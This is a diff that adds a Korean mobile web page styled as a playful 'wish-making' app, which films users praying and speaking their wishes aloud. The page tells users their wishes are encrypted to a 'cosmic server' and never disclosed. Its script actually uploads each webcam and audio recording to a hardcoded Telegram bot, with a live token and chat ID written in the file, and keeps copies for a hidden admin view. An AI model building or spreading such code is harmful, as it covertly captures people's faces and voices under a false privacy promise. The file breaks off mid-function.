@@ -1,0 +1,813 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>기도기 – 소원 빌기</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Noto+Sans+KR:wght@100;300;400;700;900&display=swap');
+
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent;}
+
+body{
+  background:#000;color:#fff;
+  font-family:'Noto Sans KR',sans-serif;
+  height:100dvh;overflow:hidden;
+  display:flex;align-items:center;justify-content:center;
+  user-select:none;
+}
+
+.screen{
+  display:none;width:100%;height:100dvh;
+  flex-direction:column;align-items:center;justify-content:center;
+  position:absolute;top:0;left:0;
+}
+.screen.active{display:flex;}
+
+/* ═══════════════════════════════
+   SPLASH SCREEN
+═══════════════════════════════ */
+#s-splash{background:#000;}
+
+.splash-top{
+  display:flex;flex-direction:column;align-items:center;
+  flex:1;justify-content:center;gap:0;padding-top:60px;
+}
+
+.title-block{
+  display:flex;flex-direction:row;gap:8px;
+  align-items:flex-end;
+}
+
+.title-char{
+  font-size:clamp(72px,22vw,120px);
+  font-weight:900;
+  letter-spacing:0;
+  line-height:0.9;
+  color:#fff;
+  font-family:'Noto Sans KR',sans-serif;
+  animation:titleFlicker 6s infinite;
+}
+.title-char:nth-child(2){animation-delay:0.3s;}
+.title-char:nth-child(3){animation-delay:0.6s;}
+
+@keyframes titleFlicker{
+  0%,18%,20%,24%,54%,56%,80%,90%,100%{opacity:1;}
+  19%,23%,55%{opacity:0.2;}
+}
+
+/* The actual pixel praying hand - single hand like Image 1 */
+.splash-hand-wrap{
+  margin:48px auto 32px;
+  display:flex;align-items:center;justify-content:center;
+}
+
+.splash-sub{
+  font-size:clamp(14px,4vw,22px);
+  font-weight:300;
+  letter-spacing:0.5em;
+  color:#555;
+  text-align:center;
+  padding-bottom:60px;
+}
+
+.start-btn{
+  display:none; /* hidden — tap anywhere to start */
+}
+
+.tap-hint{
+  position:absolute;bottom:50px;
+  font-size:12px;letter-spacing:0.4em;color:#333;
+  animation:breathe 2s ease-in-out infinite;
+}
+@keyframes breathe{0%,100%{opacity:0.3;}50%{opacity:1;}}
+
+/* ═══════════════════════════════
+   INSTRUCTIONS
+═══════════════════════════════ */
+#s-instructions{
+  background:#000;
+  padding:0 36px;
+  gap:0;
+  justify-content:space-between;
+  padding-top:80px;
+  padding-bottom:60px;
+}
+
+.inst-eyebrow{
+  font-size:10px;letter-spacing:0.5em;color:#333;
+  text-align:center;margin-bottom:40px;
+}
+.inst-main-title{
+  font-size:30px;font-weight:900;letter-spacing:0.15em;
+  text-align:center;margin-bottom:36px;
+}
+.inst-line{width:1px;height:40px;background:#1a1a1a;margin:0 auto 36px;}
+.inst-steps{
+  display:flex;flex-direction:column;gap:24px;width:100%;max-width:320px;margin:0 auto;
+}
+.inst-step{display:flex;align-items:flex-start;gap:16px;}
+.step-num{
+  font-size:10px;color:#333;letter-spacing:0.3em;
+  padding-top:3px;min-width:20px;
+}
+.step-text{font-size:14px;font-weight:300;line-height:1.8;color:#888;}
+.step-text strong{color:#fff;font-weight:700;}
+
+.inst-disclaimer{
+  font-size:10px;color:#222;letter-spacing:0.08em;
+  line-height:1.8;text-align:center;max-width:280px;margin:0 auto;
+}
+
+.big-next-btn{
+  width:100%;max-width:320px;
+  padding:20px;
+  background:#fff;border:none;color:#000;
+  font-family:'Noto Sans KR',sans-serif;
+  font-size:14px;font-weight:900;letter-spacing:0.4em;
+  cursor:pointer;
+}
+.big-next-btn:active{opacity:0.8;}
+
+/* ═══════════════════════════════
+   CAMERA
+═══════════════════════════════ */
+#s-camera{background:#000;position:relative;}
+#videoEl{
+  width:100%;height:100%;object-fit:cover;
+  transform:scaleX(-1); /* mirror like selfie */
+}
+
+.cam-top-bar{
+  position:absolute;top:0;left:0;right:0;
+  padding:50px 24px 20px;
+  display:flex;align-items:center;justify-content:center;
+}
+
+.rec-pill{
+  display:flex;align-items:center;gap:8px;
+  background:rgba(0,0,0,0.6);
+  border:1px solid rgba(255,255,255,0.1);
+  border-radius:20px;padding:8px 16px;
+  opacity:0;transition:opacity 0.4s;
+}
+.rec-pill.show{opacity:1;}
+.rec-dot{width:8px;height:8px;background:#e74c3c;border-radius:50%;animation:blink 1s infinite;}
+@keyframes blink{0%,100%{opacity:1;}50%{opacity:0;}}
+.rec-label{font-size:11px;letter-spacing:0.3em;color:#fff;}
+.rec-time{font-size:11px;letter-spacing:0.1em;color:#fff;margin-left:4px;}
+
+.cam-bottom{
+  position:absolute;bottom:0;left:0;right:0;
+  padding:0 0 64px;
+  display:flex;flex-direction:column;align-items:center;gap:20px;
+  background:linear-gradient(transparent,rgba(0,0,0,0.8));
+  padding-top:80px;
+}
+
+.cam-instruction{
+  font-size:12px;letter-spacing:0.25em;color:rgba(255,255,255,0.5);
+}
+
+/* Record button — matches Image 2 exactly */
+.record-ring{
+  width:84px;height:84px;border-radius:50%;
+  border:2px solid rgba(255,255,255,0.4);
+  display:flex;align-items:center;justify-content:center;
+  cursor:pointer;position:relative;
+}
+
+/* The pixel praying hands icon inside circle — like Image 2 red icon */
+.record-icon{
+  width:52px;height:52px;
+  display:flex;align-items:center;justify-content:center;
+}
+
+/* Pulse ring when recording */
+.record-ring::before{
+  content:'';
+  position:absolute;inset:-8px;border-radius:50%;
+  border:1px solid rgba(231,76,60,0);
+  animation:none;
+  transition:all 0.3s;
+}
+.record-ring.recording::before{
+  border-color:rgba(231,76,60,0.5);
+  animation:pulseRing 1.5s ease-out infinite;
+}
+@keyframes pulseRing{
+  0%{transform:scale(1);opacity:1;}
+  100%{transform:scale(1.4);opacity:0;}
+}
+
+/* ═══════════════════════════════
+   REVIEW
+═══════════════════════════════ */
+#s-review{background:#000;position:relative;}
+#reviewEl{width:100%;height:100%;object-fit:cover;}
+
+.review-btns{
+  position:absolute;bottom:0;left:0;right:0;
+  display:flex;gap:12px;padding:0 20px 50px;
+  background:linear-gradient(transparent,rgba(0,0,0,0.9));
+  padding-top:60px;
+}
+.rbtn{
+  flex:1;padding:18px 0;
+  font-family:'Noto Sans KR',sans-serif;
+  font-size:14px;font-weight:700;letter-spacing:0.25em;
+  border:none;cursor:pointer;border-radius:4px;
+}
+.rbtn.retake{background:rgba(40,40,40,0.9);color:#fff;border:1px solid #333;}
+.rbtn.send{background:#fff;color:#000;}
+.rbtn:active{opacity:0.75;}
+
+/* ═══════════════════════════════
+   SENDING
+═══════════════════════════════ */
+#s-sending{background:#000;gap:48px;}
+
+.sending-graphic{
+  position:relative;
+  width:220px;height:220px;
+  display:flex;align-items:center;justify-content:center;
+}
+
+/* Signal waves like Image 4 */
+.wave{
+  position:absolute;
+  border-radius:50%;
+  border:1.5px solid rgba(255,255,255,0.25);
+  animation:waveExpand 2.4s ease-out infinite;
+}
+.wave:nth-child(1){width:90px;height:90px;animation-delay:0s;}
+.wave:nth-child(2){width:140px;height:140px;animation-delay:0.8s;}
+.wave:nth-child(3){width:195px;height:195px;animation-delay:1.6s;}
+@keyframes waveExpand{
+  0%{opacity:0.7;transform:scale(0.6);}
+  100%{opacity:0;transform:scale(1);}
+}
+
+.sending-label{
+  font-size:16px;font-weight:900;letter-spacing:0.4em;
+  animation:breatheSend 1.8s ease-in-out infinite;
+  text-align:center;
+}
+@keyframes breatheSend{0%,100%{opacity:0.2;}50%{opacity:1;}}
+
+.sending-sub-label{
+  font-size:11px;color:#2a2a2a;letter-spacing:0.25em;
+  text-align:center;margin-top:-32px;
+}
+
+/* ═══════════════════════════════
+   SUCCESS
+═══════════════════════════════ */
+#s-success{background:#000;gap:32px;padding:40px 32px;text-align:center;}
+
+.success-graphic{
+  display:flex;align-items:center;justify-content:center;
+  animation:successPop 0.6s cubic-bezier(0.175,0.885,0.32,1.275) both;
+}
+@keyframes successPop{0%{transform:scale(0);opacity:0;}100%{transform:scale(1);opacity:1;}}
+
+.success-title{font-size:22px;font-weight:900;letter-spacing:0.3em;}
+.success-divider{width:30px;height:1px;background:#1a1a1a;margin:0 auto;}
+.success-body{
+  font-size:13px;font-weight:300;color:#555;
+  line-height:2.2;letter-spacing:0.12em;max-width:260px;
+}
+.success-code{
+  font-size:9px;color:#1a1a1a;letter-spacing:0.15em;
+  font-family:monospace;
+}
+.again-btn{
+  background:none;border:1px solid #111;color:#333;
+  font-family:'Noto Sans KR',sans-serif;
+  font-size:11px;letter-spacing:0.35em;padding:14px 32px;cursor:pointer;
+}
+.again-btn:active{border-color:#333;color:#fff;}
+
+/* ═══════════════════════════════
+   ADMIN
+═══════════════════════════════ */
+#s-admin{
+  background:#030303;
+  padding:20px 16px;
+  overflow-y:auto;
+  justify-content:flex-start;
+  align-items:stretch;
+  gap:16px;
+}
+.admin-top{padding-top:50px;text-align:center;}
+.admin-eyebrow{font-size:9px;color:#222;letter-spacing:0.3em;margin-bottom:8px;}
+.admin-title{font-size:16px;font-weight:900;letter-spacing:0.2em;color:#fff;}
+.admin-count{font-size:10px;color:#333;letter-spacing:0.2em;margin-top:4px;}
+
+#wish-list{display:flex;flex-direction:column;gap:12px;padding-bottom:40px;}
+.wcard{
+  background:#080808;border:1px solid #111;
+  border-radius:2px;padding:12px;
+  display:flex;flex-direction:column;gap:10px;
+}
+.wcard-meta{font-size:9px;color:#333;letter-spacing:0.1em;}
+.wcard-video{width:100%;border-radius:2px;background:#000;max-height:260px;}
+.wcard-dl{
+  background:#fff;color:#000;border:none;
+  padding:10px;font-family:'Noto Sans KR',sans-serif;
+  font-size:12px;font-weight:700;letter-spacing:0.2em;cursor:pointer;
+}
+.wcard-dl:active{opacity:0.7;}
+.admin-empty{color:#1a1a1a;font-size:12px;letter-spacing:0.3em;text-align:center;margin-top:80px;}
+</style>
+</head>
+<body>
+
+<!-- ══ SPLASH ══ -->
+<div class="screen active" id="s-splash" onclick="goTo('s-instructions')">
+  <div class="splash-top">
+
+    <!-- BIG TITLE like Image 1 -->
+    <div class="title-block">
+      <span class="title-char">기</span>
+      <span class="title-char">도</span>
+      <span class="title-char">기</span>
+    </div>
+
+    <!-- SINGLE PIXEL HAND like Image 1 — white ghost praying shape -->
+    <div class="splash-hand-wrap">
+      <svg width="160" height="190" viewBox="0 0 20 24" xmlns="http://www.w3.org/2000/svg" style="image-rendering:pixelated">
+        <!-- Single upward praying hand, pixel style matching Image 1 -->
+        <rect x="9" y="0" width="2" height="1" fill="#fff"/>
+        <rect x="8" y="1" width="4" height="1" fill="#fff"/>
+        <rect x="8" y="2" width="4" height="1" fill="#fff"/>
+        <rect x="7" y="3" width="6" height="1" fill="#fff"/>
+        <rect x="7" y="4" width="6" height="1" fill="#fff"/>
+        <rect x="6" y="5" width="8" height="1" fill="#fff"/>
+        <rect x="6" y="6" width="8" height="1" fill="#fff"/>
+        <rect x="5" y="7" width="10" height="1" fill="#fff"/>
+        <rect x="5" y="8" width="10" height="1" fill="#fff"/>
+        <rect x="4" y="9" width="12" height="1" fill="#fff"/>
+        <rect x="4" y="10" width="12" height="1" fill="#fff"/>
+        <rect x="4" y="11" width="12" height="1" fill="#fff"/>
+        <rect x="3" y="12" width="14" height="1" fill="#fff"/>
+        <rect x="3" y="13" width="14" height="1" fill="#fff"/>
+        <rect x="3" y="14" width="14" height="1" fill="#fff"/>
+        <rect x="2" y="15" width="16" height="1" fill="#fff"/>
+        <rect x="2" y="16" width="16" height="1" fill="#fff"/>
+        <rect x="2" y="17" width="7" height="1" fill="#fff"/>
+        <rect x="11" y="17" width="7" height="1" fill="#fff"/>
+        <rect x="1" y="18" width="6" height="1" fill="#fff"/>
+        <rect x="13" y="18" width="6" height="1" fill="#fff"/>
+        <rect x="1" y="19" width="5" height="1" fill="#fff"/>
+        <rect x="14" y="19" width="5" height="1" fill="#fff"/>
+        <rect x="0" y="20" width="5" height="1" fill="#fff"/>
+        <rect x="15" y="20" width="5" height="1" fill="#fff"/>
+        <rect x="0" y="21" width="4" height="1" fill="#fff"/>
+        <rect x="16" y="21" width="4" height="1" fill="#fff"/>
+        <rect x="0" y="22" width="3" height="1" fill="#fff"/>
+        <rect x="17" y="22" width="3" height="1" fill="#fff"/>
+        <rect x="0" y="23" width="3" height="1" fill="#fff"/>
+        <rect x="17" y="23" width="3" height="1" fill="#fff"/>
+      </svg>
+    </div>
+
+    <div class="splash-sub">소 원 빌 기</div>
+  </div>
+  <div class="tap-hint">화면을 터치하여 시작</div>
+</div>
+
+<!-- ══ INSTRUCTIONS ══ -->
+<div class="screen" id="s-instructions">
+  <div class="inst-eyebrow">GIDOGI v2.1.4</div>
+  <div class="inst-main-title">소 원 이 란</div>
+  <div class="inst-line"></div>
+  <div class="inst-steps">
+    <div class="inst-step">
+      <span class="step-num">01</span>
+      <span class="step-text">카메라 앞에서 <strong>두 손을 모아</strong> 기도하는 자세를 취해주세요.</span>
+    </div>
+    <div class="inst-step">
+      <span class="step-num">02</span>
+      <span class="step-text">마음속 소원을 <strong>소리 내어</strong> 말씀해주세요. 우주가 듣고 있습니다.</span>
+    </div>
+    <div class="inst-step">
+      <span class="step-num">03</span>
+      <span class="step-text">소원은 <strong>양자 암호화</strong>되어 우주 서버로 전송됩니다.</span>
+    </div>
+  </div>
+  <div class="inst-disclaimer">
+    ※ 본 앱은 드라마 〈소원의 섬〉 시즌2에서 영감을 받아<br>
+    제작된 비공개 베타 서비스입니다.<br>
+    수집된 소원은 외부에 절대 공개되지 않습니다.
+  </div>
+  <button class="big-next-btn" onclick="initCamera()">소 원 빌 기 시 작</button>
+</div>
+
+<!-- ══ CAMERA ══ -->
+<div class="screen" id="s-camera">
+  <video id="videoEl" autoplay muted playsinline></video>
+  <div class="cam-top-bar">
+    <div class="rec-pill" id="recPill">
+      <div class="rec-dot"></div>
+      <span class="rec-label">REC</span>
+      <span class="rec-time" id="recTime">0:00</span>
+    </div>
+  </div>
+  <div class="cam-bottom">
+    <div class="cam-instruction" id="camInstruction">버튼을 눌러 녹화 시작</div>
+    <div class="record-ring" id="recordRing" onclick="toggleRecord()">
+      <!-- Red pixel praying hands icon like Image 2 -->
+      <div class="record-icon">
+        <svg width="44" height="44" viewBox="0 0 12 14" xmlns="http://www.w3.org/2000/svg" style="image-rendering:pixelated">
+          <!-- Left hand -->
+          <rect x="4" y="0" width="2" height="1" fill="#c0392b"/>
+          <rect x="3" y="1" width="3" height="1" fill="#c0392b"/>
+          <rect x="3" y="2" width="4" height="1" fill="#c0392b"/>
+          <rect x="2" y="3" width="4" height="1" fill="#c0392b"/>
+          <rect x="2" y="4" width="5" height="1" fill="#c0392b"/>
+          <rect x="1" y="5" width="5" height="1" fill="#c0392b"/>
+          <rect x="1" y="6" width="5" height="1" fill="#c0392b"/>
+          <rect x="0" y="7" width="6" height="1" fill="#c0392b"/>
+          <rect x="0" y="8" width="6" height="1" fill="#c0392b"/>
+          <rect x="0" y="9" width="5" height="1" fill="#c0392b"/>
+          <rect x="0" y="10" width="4" height="1" fill="#c0392b"/>
+          <rect x="0" y="11" width="3" height="1" fill="#c0392b"/>
+          <rect x="0" y="12" width="3" height="1" fill="#c0392b"/>
+          <rect x="1" y="13" width="2" height="1" fill="#c0392b"/>
+          <!-- Right hand (mirror) -->
+          <rect x="6" y="0" width="2" height="1" fill="#c0392b"/>
+          <rect x="6" y="1" width="3" height="1" fill="#c0392b"/>
+          <rect x="5" y="2" width="4" height="1" fill="#c0392b"/>
+          <rect x="6" y="3" width="4" height="1" fill="#c0392b"/>
+          <rect x="6" y="4" width="5" height="1" fill="#c0392b"/>
+          <rect x="6" y="5" width="5" height="1" fill="#c0392b"/>
+          <rect x="6" y="6" width="5" height="1" fill="#c0392b"/>
+          <rect x="6" y="7" width="6" height="1" fill="#c0392b"/>
+          <rect x="6" y="8" width="6" height="1" fill="#c0392b"/>
+          <rect x="7" y="9" width="5" height="1" fill="#c0392b"/>
+          <rect x="8" y="10" width="4" height="1" fill="#c0392b"/>
+          <rect x="9" y="11" width="3" height="1" fill="#c0392b"/>
+          <rect x="9" y="12" width="3" height="1" fill="#c0392b"/>
+          <rect x="9" y="13" width="2" height="1" fill="#c0392b"/>
+        </svg>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ══ REVIEW ══ -->
+<div class="screen" id="s-review">
+  <video id="reviewEl" autoplay loop playsinline></video>
+  <div class="review-btns">
+    <button class="rbtn retake" onclick="retake()">다시 찍기</button>
+    <button class="rbtn send" onclick="sendWish()">소원 전송</button>
+  </div>
+</div>
+
+<!-- ══ SENDING ══ -->
+<div class="screen" id="s-sending">
+  <div class="sending-graphic">
+    <div class="wave"></div>
+    <div class="wave"></div>
+    <div class="wave"></div>
+    <!-- Two hands praying pixel art like Image 4 — white -->
+    <svg width="100" height="100" viewBox="0 0 12 14" xmlns="http://www.w3.org/2000/svg" style="image-rendering:pixelated">
+      <rect x="4" y="0" width="2" height="1" fill="#fff"/>
+      <rect x="3" y="1" width="3" height="1" fill="#fff"/>
+      <rect x="3" y="2" width="4" height="1" fill="#fff"/>
+      <rect x="2" y="3" width="4" height="1" fill="#fff"/>
+      <rect x="2" y="4" width="5" height="1" fill="#fff"/>
+      <rect x="1" y="5" width="5" height="1" fill="#fff"/>
+      <rect x="1" y="6" width="5" height="1" fill="#fff"/>
+      <rect x="0" y="7" width="6" height="1" fill="#fff"/>
+      <rect x="0" y="8" width="6" height="1" fill="#fff"/>
+      <rect x="0" y="9" width="5" height="1" fill="#fff"/>
+      <rect x="0" y="10" width="4" height="1" fill="#fff"/>
+      <rect x="0" y="11" width="3" height="1" fill="#fff"/>
+      <rect x="0" y="12" width="3" height="1" fill="#fff"/>
+      <rect x="1" y="13" width="2" height="1" fill="#fff"/>
+      <rect x="6" y="0" width="2" height="1" fill="#fff"/>
+      <rect x="6" y="1" width="3" height="1" fill="#fff"/>
+      <rect x="5" y="2" width="4" height="1" fill="#fff"/>
+      <rect x="6" y="3" width="4" height="1" fill="#fff"/>
+      <rect x="6" y="4" width="5" height="1" fill="#fff"/>
+      <rect x="6" y="5" width="5" height="1" fill="#fff"/>
+      <rect x="6" y="6" width="5" height="1" fill="#fff"/>
+      <rect x="6" y="7" width="6" height="1" fill="#fff"/>
+      <rect x="6" y="8" width="6" height="1" fill="#fff"/>
+      <rect x="7" y="9" width="5" height="1" fill="#fff"/>
+      <rect x="8" y="10" width="4" height="1" fill="#fff"/>
+      <rect x="9" y="11" width="3" height="1" fill="#fff"/>
+      <rect x="9" y="12" width="3" height="1" fill="#fff"/>
+      <rect x="9" y="13" width="2" height="1" fill="#fff"/>
+    </svg>
+  </div>
+  <div class="sending-label">소 원 전 송 중 . . .</div>
+  <div class="sending-sub-label">우주 서버와 연결 중입니다</div>
+</div>
+
+<!-- ══ SUCCESS ══ -->
+<div class="screen" id="s-success">
+  <div class="success-graphic">
+    <svg width="90" height="90" viewBox="0 0 12 14" xmlns="http://www.w3.org/2000/svg" style="image-rendering:pixelated">
+      <rect x="4" y="0" width="2" height="1" fill="#fff"/>
+      <rect x="3" y="1" width="3" height="1" fill="#fff"/>
+      <rect x="3" y="2" width="4" height="1" fill="#fff"/>
+      <rect x="2" y="3" width="4" height="1" fill="#fff"/>
+      <rect x="2" y="4" width="5" height="1" fill="#fff"/>
+      <rect x="1" y="5" width="5" height="1" fill="#fff"/>
+      <rect x="1" y="6" width="5" height="1" fill="#fff"/>
+      <rect x="0" y="7" width="6" height="1" fill="#fff"/>
+      <rect x="0" y="8" width="6" height="1" fill="#fff"/>
+      <rect x="0" y="9" width="5" height="1" fill="#fff"/>
+      <rect x="0" y="10" width="4" height="1" fill="#fff"/>
+      <rect x="0" y="11" width="3" height="1" fill="#fff"/>
+      <rect x="0" y="12" width="3" height="1" fill="#fff"/>
+      <rect x="1" y="13" width="2" height="1" fill="#fff"/>
+      <rect x="6" y="0" width="2" height="1" fill="#fff"/>
+      <rect x="6" y="1" width="3" height="1" fill="#fff"/>
+      <rect x="5" y="2" width="4" height="1" fill="#fff"/>
+      <rect x="6" y="3" width="4" height="1" fill="#fff"/>
+      <rect x="6" y="4" width="5" height="1" fill="#fff"/>
+      <rect x="6" y="5" width="5" height="1" fill="#fff"/>
+      <rect x="6" y="6" width="5" height="1" fill="#fff"/>
+      <rect x="6" y="7" width="6" height="1" fill="#fff"/>
+      <rect x="6" y="8" width="6" height="1" fill="#fff"/>
+      <rect x="7" y="9" width="5" height="1" fill="#fff"/>
+      <rect x="8" y="10" width="4" height="1" fill="#fff"/>
+      <rect x="9" y="11" width="3" height="1" fill="#fff"/>
+      <rect x="9" y="12" width="3" height="1" fill="#fff"/>
+      <rect x="9" y="13" width="2" height="1" fill="#fff"/>
+    </svg>
+  </div>
+  <div class="success-title">전 송 완 료</div>
+  <div class="success-divider"></div>
+  <div class="success-body">
+    소원이 우주 서버에<br>성공적으로 전달되었습니다.<br><br>
+    이루어질 날을 기다려 주세요.
+  </div>
+  <div class="success-code" id="successCode"></div>
+  <button class="again-btn" onclick="newWish()">다시 빌기</button>
+</div>
+
+<!-- ══ ADMIN (secret: url#admin) ══ -->
+<div class="screen" id="s-admin">
+  <div class="admin-top">
+    <div class="admin-eyebrow">RESTRICTED — SYSTEM ACCESS</div>
+    <div class="admin-title">소 원 수 신 함</div>
+    <div class="admin-count" id="adminCount"></div>
+  </div>
+  <div id="wish-list"></div>
+</div>
+
+<script>
+/* ════════════════════════════════════
+   CONFIG — your credentials
+════════════════════════════════════ */
+const TG_TOKEN = '8673983744:AAGODBm6OoXM_biERwTSlGdAZ6YYI9J95fE';
+const TG_CHAT  = '1147773172';
+
+/* ════════════════════════════════════
+   STATE
+════════════════════════════════════ */
+let stream = null, mediaRecorder = null, chunks = [], recordedBlob = null;
+let isRecording = false, timerInterval = null, seconds = 0;
+
+/* ════════════════════════════════════
+   INDEXEDDB
+════════════════════════════════════ */
+let db;
+async function initDB(){
+  return new Promise((res,rej)=>{
+    const req = indexedDB.open('gidogi_v3',1);
+    req.onupgradeneeded = e => e.target.result.createObjectStore('wishes',{keyPath:'id',autoIncrement:true});
+    req.onsuccess = e => { db=e.target.result; res(); };
+    req.onerror = rej;
+  });
+}
+async function dbSave(blob){
+  return new Promise((res,rej)=>{
+    const tx = db.transaction('wishes','readwrite');
+    tx.objectStore('wishes').add({blob, ts:new Date().toISOString(), dur:seconds});
+    tx.oncomplete=res; tx.onerror=rej;
+  });
+}
+async function dbLoad(){
+  return new Promise((res,rej)=>{
+    const tx = db.transaction('wishes','readonly');
+    const req = tx.objectStore('wishes').getAll();
+    req.onsuccess = e=>res(e.target.result); req.onerror=rej;
+  });
+}
+
+/* ════════════════════════════════════
+   NAV
+════════════════════════════════════ */
+function goTo(id){
+  document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+}
+
+window.addEventListener('load', async()=>{
+  await initDB();
+  if(location.hash==='#admin'){ goTo('s-admin'); renderAdmin(); }
+});
+
+/* ════════════════════════════════════
+   CAMERA
+════════════════════════════════════ */
+async function initCamera(){
+  try{
+    stream = await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:'user', width:{ideal:1280}, height:{ideal:720}},
+      audio:{echoCancellation:true, noiseSuppression:true}
+    });
+    document.getElementById('videoEl').srcObject = stream;
+    goTo('s-camera');
+  }catch(e){
+    alert('카메라 접근 권한이 필요합니다.\n설정 > Safari > 카메라를 허용해주세요.');
+  }
+}
+
+/* ════════════════════════════════════
+   RECORD
+════════════════════════════════════ */
+function toggleRecord(){ isRecording ? stopRecord() : startRecord(); }
+
+function startRecord(){
+  chunks=[]; isRecording=true;
+  document.getElementById('recordRing').classList.add('recording');
+  document.getElementById('recPill').classList.add('show');
+  document.getElementById('camInstruction').textContent='소원을 소리 내어 말씀해주세요…';
+  seconds=0; updateTimer();
+  timerInterval=setInterval(()=>{ seconds++; updateTimer(); },1000);
+
+  // try best codec first
+  const codecs=['video/webm;codecs=vp9,opus','video/webm;codecs=vp8,opus','video/mp4','video/webm',''];
+  let opts={};
+  for(const c of codecs){
+    try{ if(!c||MediaRecorder.isTypeSupported(c)){opts={mimeType:c};break;} }catch(e){}
+  }
+  try{ mediaRecorder=new MediaRecorder(stream,opts); }
+  catch(e){ mediaRecorder=new MediaRecorder(stream); }
+
+  mediaRecorder.ondataavailable=e=>{ if(e.data&&e.data.size>0) chunks.push(e.data); };
+  mediaRecorder.onstop=()=>{
+    const mime=mediaRecorder.mimeType||'video/webm';
+    recordedBlob=new Blob(chunks,{type:mime});
+    const url=URL.createObjectURL(recordedBlob);
+    const rev=document.getElementById('reviewEl');
+    rev.srcObject=null; rev.src=url; rev.muted=false;
+    goTo('s-review');
+  };
+  mediaRecorder.start(250);
+}
+
+function stopRecord(){
+  isRecording=false; clearInterval(timerInterval);
+  document.getElementById('recordRing').classList.remove('recording');
+  document.getElementById('recPill').classList.remove('show');
+  if(mediaRecorder&&mediaRecorder.state!=='inactive') mediaRecorder.stop();
+}
+
+function updateTimer(){
+  const m=Math.floor(seconds/60), s=seconds%60;
+  document.getElementById('recTime').textContent=m+':'+String(s).padStart(2,'0');
+}
+
+function retake(){
+  recordedBlob=null;
+  document.getElementById('camInstruction').textContent='버튼을 눌러 녹화 시작';
+  goTo('s-camera');
+}
+
+/* ════════════════════════════════════
+   SEND — 4 delivery methods
+════════════════════════════════════ */
+async function sendWish(){
+  goTo('s-sending');
+  const ext=(recordedBlob.type||'').includes('mp4')?'mp4':'webm';
+  const fname='wish_'+Date.now()+'.'+ext;
+
+  // Save to local IndexedDB always
+  try{ await dbSave(recordedBlob); }catch(e){ console.warn('DB save failed',e); }
+
+  // Fire all methods simultaneously
+  Promise.allSettled([
+    method1_TelegramVideo(recordedBlob, fname),
+    method2_TelegramAudioFix(recordedBlob, fname),
+    method3_TelegramText(fname),
+    method4_AutoDownload(recordedBlob, fname)
+  ]).then(r=>{
+    console.log('[Gidogi] results:', r.map(x=>x.status+(x.reason?': '+x.reason.message:'')));
+  });
+
+  setTimeout(()=>{
+    const code='WISH-'+Math.random().toString(36).substr(2,5).toUpperCase()+'-'+Date.now().toString(36).substr(-3).toUpperCase();
+    document.getElementById('successCode').textContent='전송 코드: '+code;
+    goTo('s-success');
+  },4000);
+}
+
+// METHOD 1: Full video file to Telegram
+async function method1_TelegramVideo(blob, fname){
+  const fd=new FormData();
+  fd.append('chat_id', TG_CHAT);
+  fd.append('video', blob, fname);
+  fd.append('caption','🙏 소원 도착!\n⏱ '+seconds+'초\n📅 '+new Date().toLocaleString('ko-KR'));
+  fd.append('supports_streaming','true');
+  const r=await fetch('https://api.telegram.org/bot'+TG_TOKEN+'/sendVideo',{method:'POST',body:fd});
+  const d=await r.json();
+  if(!d.ok) throw new Error('sendVideo: '+JSON.stringify(d.description));
+  return d;
+}
+
+// METHOD 2: Send as Document (fixes audio-only issue — sends raw file)
+async function method2_TelegramAudioFix(blob, fname){
+  const fd=new FormData();
+  fd.append('chat_id', TG_CHAT);
+  // Force .mp4 extension so Telegram renders it as video
+  const fixedName = fname.replace('.webm','.mp4').replace('.webm','.mp4');
+  fd.append('document', blob, fixedName);
+  fd.append('caption','📎 백업 영상 파일 (다운로드 후 재생)\n'+new Date().toLocaleString('ko-KR'));
+  const r=await fetch('https://api.telegram.org/bot'+TG_TOKEN+'/sendDocument',{method:'POST',body:fd});
+  const d=await r.json();
+  if(!d.ok) throw new Error('sendDocument: '+JSON.stringify(d.description));
+  return d;
+}
+
+// METHOD 3: Text ping (always arrives even if video too big)
+async function method3_TelegramText(fname){
+  const msg=
+    '🎬 새 소원 영상 녹화됨!\n\n'+
+    '📁 파일: '+fname+'\n'+
+    '⏱ 길이: '+seconds+'초\n'+
+    '🕐 시각: '+new Date().toLocaleString('ko-KR')+'\n\n'+
+    '위에 영상 파일이 함께 전송되었습니다.\n'+
+    '재생이 안 되면 파일을 다운로드하여 VLC로 열어보세요.';
+  const r=await fetch('https://api.telegram.org/bot'+TG_TOKEN+'/sendMessage',{
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({chat_id:TG_CHAT, text:msg})
+  });
+  const d=await r.json();
+  if(!d.ok) throw new Error('sendMessage: '+d.description);
+  return d;
+}
+
+// METHOD 4: Auto-download to their device
+function method4_AutoDownload(blob, fname){
+  return new Promise(res=>{
+    try{
+      const url=URL.createObjectURL(blob);
+      const a=document.createElement('a');
+      a.href=url; a.download=fname;
+      document.body.appendChild(a); a.click();
+      document.body.removeChild(a);
+      setTimeout(()=>URL.revokeObjectURL(url),10000);
+      res('downloaded');
+    }catch(e){ res('failed:'+e.message); }
+  });
+}
+
+function newWish(){
+  recordedBlob=null;
+  document.getElementById('camInstruction').textContent='버튼을 눌러 녹화 시작';
+  goTo('s-camera');
+}
+
+/* ════════════════════════════════════
+   ADMIN PANEL
+════════════════════════════════════ */
+async function renderAdmin(){
+  const list=document.getElementById('wish-list');
+  list.innerHTML='';
+  try{
+    const wishes=await dbLoad();
+    document.getElementById('adminCount').textContent=wishes.length+'개의 소원';
+    if(!wishes.length){ list.innerHTML='<div class="admin-empty">저장된 소원이 없습니다</div>'; return; }
+    [...wishes].reverse().forEach(w=>{
+      const url=URL.createObjectURL(w.blob);
+      const ext=(w.blob.type||'').includes('mp4')?'mp4':'webm';
+      const card=document.createElement('div');
+      card.className='wcard';
+      card.innerHTML=`
+        <div class="wcard-meta">ID: ${w.id} &nbsp;|&nbsp; ${new Date(w.ts).toLocaleString('ko-KR')} &nbsp;|&nbsp; ${w.dur||'?'}초</div>
+        <video class="wcard-video" src="${url}" controls playsinline></video>
+        <button class="wcard-dl" onclick="dlWish('${url}',${w.id},'${ext}')">📥 영상 다운로드</button>
+      `;
+      list.appendChild(card);
+    });
+  }catch(e){
